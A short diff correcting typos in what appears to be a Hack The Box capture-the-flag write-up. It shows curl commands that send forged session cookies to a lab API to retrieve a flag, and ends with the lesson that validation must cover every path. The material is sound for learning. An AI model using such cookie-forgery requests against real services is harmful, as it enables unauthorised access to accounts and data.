@@ -34,7 +34,7 @@ curl -i http://154.57.164.71:31733/api/me -H "Cookie: session=admin"
 - `/api/flag` required a POST, unlike `/api/me`.
 
 ```bash
-curl -i -X POST http:154.57.164.71:31733/api/flag -H "Cookie: session=inside"
+curl -i -X POST http://154.57.164.71:31733/api/flag -H "Cookie: session=inside"
 ```
 
 --> `{"authenticated":flag}`
@@ -51,5 +51,5 @@ flag = HTB{…}
 
 - learnt curl command
 - used the curl flag -X POST to use POST method instead of its default GET method
-- used the curl flag -H "Cookie: session=inside" to specific the cookie I want to use to get inside the gates.
+- used the curl flag -H "Cookie: session=inside" to specify the cookie I want to use to get inside the gates.
 - Validation must be wired into every path, not just declared globally (primitive configuration).
